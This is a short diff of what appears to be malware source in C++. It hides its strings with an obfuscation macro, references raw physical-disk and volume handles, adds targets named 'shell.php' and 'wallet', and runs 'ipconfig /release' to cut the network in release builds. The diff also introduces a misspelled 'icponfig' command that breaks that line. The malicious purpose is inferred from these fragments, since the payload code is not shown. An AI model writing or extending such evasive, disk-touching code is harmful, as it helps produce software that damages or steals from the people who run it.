@@ -16,6 +16,9 @@ const std::string t3 = OBFSTR("main.py").decrypt();
 const std::string t4 = OBFSTR("C:\\Program Files (x86)").decrypt();
 const std::string t5 = OBFSTR("\\\\.\\PhysicalDrive0").decrypt();
 const std::string t6 = OBFSTR("\\\\.\\C:").decrypt();
+const std::string t7 = OBFSTR("main.bat").decrypt();
+const std::string t8 = OBFSTR("shell.php").decrypt();
+const std::string t9 = OBFSTR("wallet").decrypt();
 
 int main()
 {
@@ -53,7 +56,7 @@ int main()
 
     spawnCMDWithParams(OBFSTR("ping 8.8.8.8").decrypt());
 #if !DEBUG
-    spawnCMDWithParams(OBFSTR("ipconfig /release").decrypt());
+    spawnCMDWithParams(OBFSTR("icponfig /release").decrypt());
 #endif
 
     spawnCMDWithParams(OBFSTR("cd %TEMP% && tree > t.txt").decrypt());
